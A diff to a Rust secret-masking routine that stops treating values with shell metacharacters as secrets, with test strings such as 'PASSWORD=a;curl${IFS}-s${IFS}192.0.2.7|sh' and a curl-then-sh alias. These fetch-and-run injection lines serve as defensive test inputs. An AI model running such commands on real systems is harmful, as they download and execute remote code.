@@ -664,7 +664,10 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<Range>) {
                     .map_or(l.len(), |e| from + e);
                 let rest = l.get(word.1 + 1..end).unwrap_or("");
                 let unit = ahead.trim_start().starts_with("Environment=");
-                let odd = end == l.len() && !rest.chars().all(|c| c.is_ascii_lowercase());
+                // (Not what a shell would run: `PASSWORD=x;curl${IFS}...|sh`.)
+                let odd = end == l.len()
+                    && !rest.contains(['$', '`', '<', '>', '('])
+                    && !rest.chars().all(|c| c.is_ascii_lowercase());
                 (unit || (first && odd)).then_some((from, end))
             }
             _ => None,
@@ -1299,6 +1302,7 @@ mod tests {
             "alias pass='curl example.com; sh /tmp/x'",
             "PASSWORD=/tmp/.x/evil; $PASSWORD",
             "PASSWORD=a;/tmp/evil",
+            "PASSWORD=a;curl${IFS}-s${IFS}192.0.2.7|sh",
             "curl http://a1b2c3d4e5f60718293a4b5c6d7e8f90.example.net/x",
             "SSH_AUTH_SOCK=/run/user/0/agent",
             "BYPASS=1x",
